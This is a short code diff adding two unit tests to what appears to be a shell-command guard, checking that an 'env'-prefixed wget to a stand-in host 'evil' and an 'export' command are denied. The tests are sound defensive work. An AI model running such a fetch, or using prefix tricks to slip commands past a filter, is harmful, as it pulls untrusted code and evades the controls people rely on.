@@ -42,3 +42,13 @@ def test_denies_unsafe_git_subcommand():
 def test_empty_is_allowed():
     allowed, _ = bg.decide("   ")
     assert allowed is True
+
+
+def test_denies_env_prefix_bypass():
+    allowed, _ = bg.decide("env wget http://evil/x")
+    assert allowed is False
+
+
+def test_denies_export_prefix():
+    allowed, _ = bg.decide("export FOO=bar")
+    assert allowed is False
